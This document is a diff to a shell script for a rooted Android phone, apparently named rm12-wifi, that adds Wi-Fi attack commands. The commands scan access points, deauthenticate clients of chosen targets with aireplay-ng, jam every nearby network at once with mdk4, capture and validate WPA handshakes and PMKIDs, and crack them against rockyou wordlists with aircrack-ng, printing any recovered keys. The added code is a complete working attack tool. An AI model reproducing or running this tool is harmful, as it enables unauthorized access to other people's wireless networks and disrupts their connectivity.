@@ -224,8 +224,8 @@ cmd_mon() {
     rmmod rm12_mon_inject >/dev/null 2>&1 || true
     local cur_cm=$(cat "$CON_NODE" 2>/dev/null || echo 0)
     local link_info=$(ip link show wlan0 2>/dev/null)
-    if [ "$cur_cm" = "4" ] && echo "$link_info" | grep -q "radiotap" && echo "$link_info" | grep -q "state UP"; then
-        : # Already UP in monitor mode; skip driver reinit
+    if [ "$RM12_FORCE_REINIT" != "1" ] && [ "$cur_cm" = "4" ] && echo "$link_info" | grep -q "radiotap" && echo "$link_info" | grep -q "state UP"; then
+        : # Already UP in monitor mode; skip driver reinit (unless RM12_FORCE_REINIT=1)
     else
         ip link set wlan0 down >/dev/null 2>&1 || true
         # If stuck DOWN in con_mode=4, cycle 0 -> 4 so qca_cld3_fig_v2 accepts link UP cleanly
@@ -589,6 +589,323 @@ cmd_safety() {
     echo "================================================"
 }
 
+# ===========================================================================
+# AP scan + handshake capture/crack
+# Workflow modeled on StrykerOSS (com.zalexdev.stryker wifi/Wifi.java):
+#   monitor via con_mode=4 -> airodump-ng --ignore-negative-one ->
+#   aireplay-ng -0 deauth (single) / mdk4 d amok (mass) ->
+#   detect "WPA handshake" / aircrack "1 handshake" -> aircrack-ng crack.
+# Ranking by associated-client count = Station-section rows per AP BSSID.
+# Run from the Android (root) shell; chroot tools are invoked via run_chroot.
+# ===========================================================================
+CHROOT_HS="/root/rm12hs"
+SCAN_CSV="$CHROOT$CHROOT_HS/scan-01.csv"
+APS_TMP="/data/local/tmp/.rm12_aps"
+SDCARD_CAP="/sdcard/RM12/captured"
+
+run_chroot() {
+    chroot "$CHROOT" /usr/bin/env -i PATH=/usr/sbin:/usr/bin:/sbin:/bin HOME=/root TERM=dumb sh -c "$1"
+}
+
+# Enter monitor+TX with a GUARANTEED-live RX path.
+# On this stock qca_cld3_fig_v2, airodump/aireplay/hcxdumptool bounce wlan0
+# down/up, and the driver leaves RX dead after a down-bounce in con_mode=4
+# until con_mode is cycled 0->4 (see BUILD_AND_RESEARCH_LOG). An "already UP"
+# monitor can therefore have dead RX and hand airodump 0 APs. So force a clean
+# reinit (RM12_FORCE_REINIT) rather than trusting the current state or re-tuning.
+# Verified: fresh reinit (injector loaded) = 130+ APs; stale state = 0 APs.
+ensure_mon() {
+    local f; f=$(to_freq "${1:-6}")
+    RM12_FORCE_REINIT=1 cmd_mon "$f" >/dev/null 2>&1
+}
+
+# First crack wordlist present in the chroot (plain or .gz).
+default_wordlist() {
+    local w
+    for w in /root/rockyou10k.txt /root/wordlist.txt /usr/share/wordlists/rockyou.txt /usr/share/wordlists/rockyou.txt.gz; do
+        run_chroot "[ -f '$w' ]" 2>/dev/null && { echo "$w"; return 0; }
+    done
+    return 1
+}
+
+# All-channel airodump scan -> ranked rows: clients<TAB>ssid<TAB>bssid<TAB>ch<TAB>pwr
+scan_aps() {
+    local dur="${1:-18}"
+    ensure_mon 6
+    run_chroot "mkdir -p $CHROOT_HS; rm -f $CHROOT_HS/scan-*; timeout $dur airodump-ng wlan0 --ignore-negative-one --output-format csv -w $CHROOT_HS/scan --update 2 >/dev/null 2>&1 || true"
+    [ -f "$SCAN_CSV" ] || return 0
+    awk -F, '
+        function trim(s){gsub(/^[ \r]+|[ \r]+$/,"",s);return s}
+        /^BSSID, First time seen/{sec=1;next}
+        /^Station MAC, First time seen/{sec=2;next}
+        {for(i=1;i<=NF;i++)$i=trim($i)}
+        sec==1 && $1 ~ /^([0-9A-Fa-f]{2}:){5}[0-9A-Fa-f]{2}$/ {ch[$1]=$4;ss[$1]=$(NF-1);pw[$1]=$9;en[$1]=$6;seen[$1]=1}
+        sec==2 && $1 ~ /^([0-9A-Fa-f]{2}:){5}[0-9A-Fa-f]{2}$/ {a=$6; if(a!="" && a!="(not associated)") cl[a]++}
+        END{for(b in seen) printf "%d\t%s\t%s\t%s\t%s\t%s\n", cl[b]+0,(ss[b]==""?"<hidden>":ss[b]),b,ch[b],pw[b],(en[b]==""?"?":en[b])}
+    ' "$SCAN_CSV" 2>/dev/null | sort -t "$(printf '	')" -k1,1rn -k5,5rn
+}
+
+# Station MACs associated with a given AP BSSID (max 8), space-separated.
+clients_of() {
+    awk -F, -v B="$1" '
+        function trim(s){gsub(/^[ \r]+|[ \r]+$/,"",s);return s}
+        /^BSSID, First time seen/{sec=1;next}
+        /^Station MAC, First time seen/{sec=2;next}
+        {for(i=1;i<=NF;i++)$i=trim($i)}
+        sec==2 && $1 ~ /^([0-9A-Fa-f]{2}:){5}/ && toupper($6)==toupper(B){print $1}
+    ' "$SCAN_CSV" 2>/dev/null | head -8 | tr "\n" " "
+}
+
+do_crack() {   # bssid capfile(chroot) wordlist(chroot)
+    echo "[*] Cracking with $(basename "$3")..."
+    case "$3" in
+        *.gz) run_chroot "zcat '$3' | aircrack-ng -w - -b $1 '$2' 2>/dev/null" ;;
+        *)    run_chroot "aircrack-ng -w '$3' -b $1 '$2' 2>/dev/null" ;;
+    esac | grep -iE "KEY FOUND|Passphrase not in"
+}
+
+# --- Handshake validation (wifite model) ---------------------------------
+# A cap is "usable" only if it holds a CRACKABLE EAPOL pair (M1+M2 or M2+M3;
+# M1+M3 alone is not) or a PMKID, for the TARGET bssid. hcxpcapngtool only
+# emits a WPA*0x hash line for an AP when that condition is met, so its 22000
+# output is the authoritative gate (same cross-check wifite uses).
+# Returns 0 (usable) / 1 (not). Pass verbose as $4 to print a one-line verdict.
+validate_hs() {   # capfile(chroot) bssid essid [verbose]
+    local bssid="$2" verbose="$4" tb hit
+    tb=$(echo "$bssid" | tr -d ':' | tr 'ABCDEF' 'abcdef')
+    hit=$(run_chroot "T=\$(mktemp 2>/dev/null || echo /tmp/.rm12v.22000); hcxpcapngtool -o \$T '$1' >/dev/null 2>&1; awk -F'*' -v b='$tb' 'tolower(\$4)==b && \$1==\"WPA\"{print \$2; exit}' \$T 2>/dev/null; rm -f \$T")
+    if [ -n "$hit" ]; then
+        if [ -n "$verbose" ]; then
+            case "$hit" in
+                01) echo "   [+] USABLE: PMKID present for $bssid" ;;
+                *)  echo "   [+] USABLE: crackable EAPOL pair (M1+M2 / M2+M3) for $bssid" ;;
+            esac
+        fi
+        return 0
+    fi
+    [ -n "$verbose" ] && echo "   [!] NOT usable: no crackable EAPOL pair or PMKID for $bssid"
+    return 1
+}
+
+# wifite-style multi-tool analysis printout for one target.
+analyze_hs() {   # capfile(chroot) bssid essid
+    local cap="$1" bssid="$2" essid="$3"
+    echo "[*] Handshake analysis ($bssid${essid:+ / $essid}):"
+    run_chroot "tshark -r '$cap' -Y \"eapol && wlan.bssid==$bssid\" -T fields -e wlan_rsna_eapol.keydes.msgnr 2>/dev/null | sort -un | tr '\n' ' '" 2>/dev/null \
+      | awk '{f="";for(i=1;i<=NF;i++)if($i!="")f=f" M"$i;
+             if(f=="")print "   tshark  : no EAPOL message numbers seen";
+             else{cr=(index(f,"M2")&&(index(f,"M1")||index(f,"M3")))?"crackable":"NOT crackable (need M1+M2 or M2+M3)";
+                  print "   tshark  : messages present ="f"  -> "cr}}'
+    if [ -n "$essid" ]; then
+        if run_chroot "cowpatty -r '$cap' -c -s '$essid' 2>/dev/null" | grep -qi "Collected all necessary"; then
+            echo "   cowpatty: complete 4-way for \"$essid\""
+        else echo "   cowpatty: no complete 4-way (needs full M1-M4)"; fi
+    fi
+    if run_chroot "aircrack-ng -b $bssid '$cap' 2>/dev/null" | grep -qiE "[1-9][0-9]* potential target"; then
+        echo "   aircrack: handshake present (crackable target)"
+    else echo "   aircrack: no crackable target"; fi
+    run_chroot "hcxpcapngtool -o /dev/null '$cap' 2>&1" | grep -iE "EAPOL pairs|PMKID\(|best handshakes|RSN PMKID|EAPOL M" | sed 's/^ *//; s/^/   hcx     : /' | head -4
+}
+
+# Capture one AP's handshake: airodump locked + spaced deauth, validate-in-loop,
+# validate-before-save (wifite), then analyze + crack.
+capture_hs() {   # bssid channel essid [wordlist]
+    local bssid="$1" ch="$2" essid="$3" wl="$4" clients out nm
+    clients="$(clients_of "$bssid")"
+    echo ""
+    echo "[*] Target: ${essid:-<hidden>}  $bssid  ch$ch"
+    echo "[*] Clients: [ ${clients:-none found} ]"
+    ensure_mon "$ch"
+    echo "[*] Capturing (locked airodump + spaced deauth; stops on handshake, ~115s max)..."
+    run_chroot "mkdir -p $CHROOT_HS; rm -f $CHROOT_HS/hs-*;
+        timeout 140 airodump-ng wlan0 -w $CHROOT_HS/hs --ignore-negative-one --output-format pcap -c $ch --bssid $bssid --update 2 >/dev/null 2>&1 &
+        AD=\$!; T0=\$(date +%s); END=\$((T0+115)); got=0; rnd=0;
+        sleep 4;
+        while [ \$(date +%s) -lt \$END ]; do
+            rnd=\$((rnd+1));
+            for c in ${clients:-ff:ff:ff:ff:ff:ff}; do
+                aireplay-ng --ignore-negative-one -0 4 -a $bssid -c \$c wlan0 >/dev/null 2>&1;
+                printf '\r   [cap] elapsed %3ss  deauth round %-3s  listening... ' \$(( \$(date +%s)-T0 )) \$rnd;
+                sleep 5;
+                if aircrack-ng $CHROOT_HS/hs-01.cap 2>/dev/null | grep -q '1 handshake'; then got=1; break; fi;
+            done;
+            aireplay-ng --ignore-negative-one -0 6 -a $bssid wlan0 >/dev/null 2>&1;
+            [ \$got -eq 1 ] && break;
+        done;
+        printf '\r                                                            \r';
+        kill \$AD 2>/dev/null; wait \$AD 2>/dev/null"
+    # Validate BEFORE saving (wifite): only a crackable pair/PMKID counts.
+    if validate_hs "$CHROOT_HS/hs-01.cap" "$bssid" "$essid" verbose; then
+        mkdir -p "$SDCARD_CAP" 2>/dev/null
+        nm=$(echo "${essid:-net}" | tr -c 'A-Za-z0-9._-' '_' | cut -c1-24)
+        out="$SDCARD_CAP/hs_${nm}_$(echo "$bssid" | tr ':' '-')_$(date +%Y%m%d-%H%M%S).cap"
+        run_chroot "wpaclean $CHROOT_HS/hs-clean.cap $CHROOT_HS/hs-01.cap >/dev/null 2>&1 || cp $CHROOT_HS/hs-01.cap $CHROOT_HS/hs-clean.cap"
+        cp "$CHROOT$CHROOT_HS/hs-clean.cap" "$out" 2>/dev/null || cp "$CHROOT$CHROOT_HS/hs-01.cap" "$out" 2>/dev/null
+        echo "[OK] Saved -> $out"
+        analyze_hs "$CHROOT_HS/hs-01.cap" "$bssid" "$essid"
+        [ -z "$wl" ] && wl="$(default_wordlist)"
+        if [ -n "$wl" ]; then do_crack "$bssid" "$CHROOT_HS/hs-01.cap" "$wl"
+        else echo "[i] No wordlist in chroot; crack later: aircrack-ng -w <list> -b $bssid '$out'"; fi
+        return 0
+    fi
+    echo "[!] No usable handshake for $bssid (no crackable pair; client idle/absent or 802.11w)."
+    return 1
+}
+
+# Mass capture (Stryker mass mode + wifite validation): airodump all-channels +
+# mdk4 deauth amok, live handshake counter, then per-network validate/save/crack.
+capture_all() {   # [wordlist]
+    local wl="$1" list total out nm bssid tb essid eh key
+    echo ""
+    echo "[*] MASS capture: airodump all-channels + mdk4 deauth amok (~90s). Live counter:"
+    ensure_mon 6
+    run_chroot "mkdir -p $CHROOT_HS; rm -f $CHROOT_HS/mass-*;
+        timeout 95 airodump-ng wlan0 -w $CHROOT_HS/mass --ignore-negative-one --output-format pcap,csv --update 3 >/dev/null 2>&1 &
+        AD=\$!; sleep 3;
+        timeout 90 mdk4 wlan0 d >/dev/null 2>&1 &
+        MK=\$!; T0=\$(date +%s);
+        while kill -0 \$AD 2>/dev/null; do
+            sleep 5;
+            n=\$(aircrack-ng $CHROOT_HS/mass-01.cap 2>/dev/null | grep -icE '\\(1 handshake|[1-9][0-9]* handshake');
+            printf '\r   [mass] elapsed %3ss   handshakes so far: %s   ' \$(( \$(date +%s)-T0 )) \$n;
+        done;
+        printf '\r                                                        \r';
+        kill \$MK 2>/dev/null; wait \$MK 2>/dev/null"
+    mkdir -p "$SDCARD_CAP" 2>/dev/null
+    # Enumerate networks with a USABLE capture (hcxpcapngtool 22000: bssid<TAB>essid_hex)
+    list=$(run_chroot "hcxpcapngtool -o $CHROOT_HS/mass.22000 $CHROOT_HS/mass-01.cap >/dev/null 2>&1; awk -F'*' '\$1==\"WPA\"{print tolower(\$4)\"\t\"\$6}' $CHROOT_HS/mass.22000 2>/dev/null | sort -u")
+    total=$(echo "$list" | awk -F'\t' 'NF&&$1!=""{print $1}' | sort -u | grep -c .)
+    echo ""
+    echo "=== MASS RESULT: ${total:-0} network(s) with a usable handshake/PMKID ==="
+    [ "${total:-0}" -eq 0 ] 2>/dev/null && { echo "[!] Nothing usable captured."; return 1; }
+    out="$SDCARD_CAP/MassHS_$(date +%Y%m%d-%H%M%S).cap"
+    cp "$CHROOT$CHROOT_HS/mass-01.cap" "$out" 2>/dev/null
+    echo "[OK] Combined capture saved -> $out"
+    [ -z "$wl" ] && wl="$(default_wordlist)"
+    # Per-network validate + crack
+    for tb in $(echo "$list" | awk -F'\t' 'NF&&$1!=""{print $1}' | sort -u); do
+        bssid=$(echo "$tb" | sed 's/\(..\)/\1:/g; s/:$//')
+        eh=$(echo "$list" | awk -F'\t' -v b="$tb" '$1==b{print $2; exit}')
+        essid=""
+        [ -n "$eh" ] && essid=$(printf "$(echo "$eh" | sed 's/\(..\)/\\x\1/g')" 2>/dev/null)
+        if validate_hs "$CHROOT_HS/mass-01.cap" "$bssid" "$essid"; then
+            echo "  [✓] ${essid:-<hidden>} ($bssid) — usable"
+            if [ -n "$wl" ]; then
+                key=$(run_chroot "aircrack-ng -w '$wl' -b $bssid $CHROOT_HS/mass-01.cap 2>/dev/null" | grep -i "KEY FOUND" | sed -E 's/.*\[[ ]*(.*[^ ])[ ]*\].*/\1/')
+                [ -n "$key" ] && echo "       KEY FOUND: $key" || echo "       (not in wordlist)"
+            fi
+        fi
+    done
+    echo ""
+    echo "[OK] Mass capture complete: $total usable, saved to $SDCARD_CAP/"
+}
+
+# wifite-style target table (NUM / ESSID / CH / ENCR / PWR / CLIENTS), ranked by clients.
+print_ap_table() {
+    local B R G C Y D
+    if [ -t 1 ]; then B='\033[1m'; R='\033[0m'; G='\033[32m'; C='\033[36m'; Y='\033[33m'; D='\033[2m'; else B=''; R=''; G=''; C=''; Y=''; D=''; fi
+    printf "${B}   NUM  ESSID                          CH   ENCR    PWR    CLIENTS${R}\n"
+    printf "${D}   ---  -----------------------------  ---  ------  -----  -------${R}\n"
+    awk -F'\t' -v g="$G" -v c="$C" -v y="$Y" -v z="$R" '
+        { ssid=$2; if(length(ssid)>29) ssid=substr(ssid,1,28)".";
+          enc=$6; if(enc ~ /WPA3/)enc="WPA3"; else if(enc ~ /WPA2/)enc="WPA2"; else if(enc ~ /WPA/)enc="WPA"; else if(enc ~ /WEP/)enc="WEP"; else if(enc=="" || enc=="?")enc="OPN";
+          printf "   %s%3d%s  %-29s  %s%-3s%s  %-6s  %s%4sdB%s  %s%5d%s\n", g,NR,z, ssid, c,$4,z, enc, "",$5,"", y,$1,z }' "$APS_TMP"
+}
+
+# Expand a wifite-style selection ("1" / "1,3,5" / "2-4" / mixed) into indices.
+parse_selection() {
+    local tok a b i out=""
+    for tok in $(echo "$1" | tr ',' ' '); do
+        case "$tok" in
+            *-*) a=${tok%%-*}; b=${tok##*-}
+                 case "$a$b" in *[!0-9]*) continue ;; esac
+                 i=$a; while [ "$i" -le "$b" ] 2>/dev/null; do out="$out $i"; i=$((i+1)); done ;;
+            *[!0-9]*) continue ;;
+            "") continue ;;
+            *) out="$out $tok" ;;
+        esac
+    done
+    echo $out
+}
+
+cmd_scan_aps() {
+    echo "[*] Scanning all channels for APs (~30s, monitor mode)..."
+    scan_aps 30 > "$APS_TMP"
+    cmd_managed >/dev/null 2>&1
+    local cnt; cnt=$(grep -c . "$APS_TMP" 2>/dev/null)
+    [ "${cnt:-0}" -eq 0 ] 2>/dev/null && { echo "[!] No APs found (Wi-Fi quiet or monitor failed)."; return 1; }
+    echo ""; print_ap_table; echo ""
+    echo "Attack one: 'rm12-wifi handshake' (interactive) or 'rm12-wifi handshake <ssid|bssid>'."
+}
+
+# Offline validate/analyze an existing capture (wifite --check equivalent).
+cmd_hs_check() {   # capfile [bssid] [essid]
+    local cf="$1" bssid="$2" essid="$3" cc l tb eh
+    [ -z "$cf" ] && { echo "Usage: rm12-wifi hs-check <capfile> [bssid] [essid]"; return 1; }
+    case "$cf" in
+        "$CHROOT"/*)         cc=${cf#"$CHROOT"} ;;
+        /root/*|/tmp/*)      cc="$cf" ;;
+        /sdcard/*|/storage/*) cp "$cf" "$CHROOT/root/.rm12check.cap" 2>/dev/null; cc="/root/.rm12check.cap" ;;
+        /*)                  cc="$cf" ;;
+        *) if   [ -f "$CHROOT$CHROOT_HS/$cf" ]; then cc="$CHROOT_HS/$cf";
+           elif [ -f "$CHROOT/root/hs/$cf" ];   then cc="/root/hs/$cf";
+           else cc="$cf"; fi ;;
+    esac
+    run_chroot "[ -f '$cc' ]" || { echo "[!] cap not found: $cf"; return 1; }
+    if [ -z "$bssid" ]; then
+        l=$(run_chroot "hcxpcapngtool -o /tmp/.c22 '$cc' >/dev/null 2>&1; awk -F'*' '\$1==\"WPA\"{print \$4\"\t\"\$6; exit}' /tmp/.c22 2>/dev/null; rm -f /tmp/.c22")
+        tb=$(echo "$l" | cut -f1)
+        [ -n "$tb" ] && bssid=$(echo "$tb" | sed 's/\(..\)/\1:/g; s/:$//')
+        eh=$(echo "$l" | cut -f2)
+        [ -z "$essid" ] && [ -n "$eh" ] && essid=$(printf "$(echo "$eh" | sed 's/\(..\)/\\x\1/g')" 2>/dev/null)
+    fi
+    [ -z "$bssid" ] && { echo "[!] Could not read BSSID from cap; pass it: hs-check <cap> <bssid> [essid]"; return 1; }
+    echo "[*] Checking $cf  (bssid=$bssid${essid:+ essid=$essid})"
+    analyze_hs "$cc" "$bssid" "$essid"
+    validate_hs "$cc" "$bssid" "$essid" verbose
+}
+
+cmd_handshake() {
+    local target="$1" wl="$2" line sel idxs n i cnt
+    if [ -n "$target" ] && [ "$target" != "all" ]; then
+        echo "[*] Scanning to locate '$target'..."
+        scan_aps 15 > "$APS_TMP"
+        case "$target" in
+            *:*:*:*:*:*) line=$(grep -i "$target" "$APS_TMP" | head -1) ;;
+            *)           line=$(awk -F'\t' -v s="$target" 'tolower($2)==tolower(s){print;exit}' "$APS_TMP") ;;
+        esac
+        [ -z "$line" ] && { echo "[!] '$target' not found in scan."; cmd_managed >/dev/null 2>&1; return 1; }
+        capture_hs "$(echo "$line" | cut -f3)" "$(echo "$line" | cut -f4)" "$(echo "$line" | cut -f2)" "$wl"
+        cmd_managed >/dev/null 2>&1; return
+    fi
+    if [ "$target" = "all" ]; then capture_all "$wl"; cmd_managed >/dev/null 2>&1; return; fi
+
+    echo "[*] Scanning all channels for APs (~30s)..."
+    scan_aps 30 > "$APS_TMP"
+    local cnt; cnt=$(grep -c . "$APS_TMP" 2>/dev/null)
+    [ "${cnt:-0}" -eq 0 ] 2>/dev/null && { echo "[!] No APs found."; cmd_managed >/dev/null 2>&1; return 1; }
+    echo ""; print_ap_table; echo ""
+    printf "\033[32m[+]\033[0m select target(s)  (e.g. 1 · 1,3,5 · 2-4),  'all' for mass capture,  'q' to quit: "
+    read sel
+    case "$sel" in
+        ""|q|Q)  echo "[*] Cancelled." ;;
+        all|ALL) capture_all "$wl" ;;
+        *) idxs=$(parse_selection "$sel")
+           if [ -z "$idxs" ]; then echo "[!] Nothing valid selected."; else
+               n=0
+               for i in $idxs; do
+                   line=$(sed -n "${i}p" "$APS_TMP")
+                   [ -z "$line" ] && { echo "[!] No AP #$i, skipping."; continue; }
+                   n=$((n+1))
+                   echo ""
+                   echo "========== [$n] attacking #$i: $(echo "$line" | cut -f2) ($(echo "$line" | cut -f3)) =========="
+                   capture_hs "$(echo "$line" | cut -f3)" "$(echo "$line" | cut -f4)" "$(echo "$line" | cut -f2)" "$wl"
+               done
+           fi ;;
+    esac
+    cmd_managed >/dev/null 2>&1
+}
+
 case "${1:-status}" in
     status)    cmd_status ;;
     scan-rank) cmd_scan_rank ;;
@@ -596,13 +913,16 @@ case "${1:-status}" in
     tx-rate) cmd_tx_rate "$2" ;;
     tune)    cmd_tune "$2" ;;
     hop)     cmd_hop "$2" "$3" ;;
+    scan-aps)     cmd_scan_aps ;;
+    handshake|hs) cmd_handshake "$2" "$3" ;;
+    hs-check|check) cmd_hs_check "$2" "$3" "$4" ;;
     managed) cmd_managed ;;
     health)  cmd_health ;;
     safety)  cmd_safety ;;
     ota)     cmd_ota "$2" ;;
     reset)   cmd_reset ;;
     *)
-        echo "Usage: rm12-wifi <status | scan-rank | mon [auto|ch|freq] [fps] | tx-rate <1-1000> | tune <ch|freq> | hop | health | safety | ota [status|block|unblock] | managed | reset>"
+        echo "Usage: rm12-wifi <status | scan-rank | scan-aps | handshake [ssid|bssid|all] [wordlist] | hs-check <cap> [bssid] [essid] | mon [auto|ch|freq] [fps] | tx-rate <1-1000> | tune <ch|freq> | hop | health | safety | ota [status|block|unblock] | managed | reset>"
         exit 1
         ;;
 esac
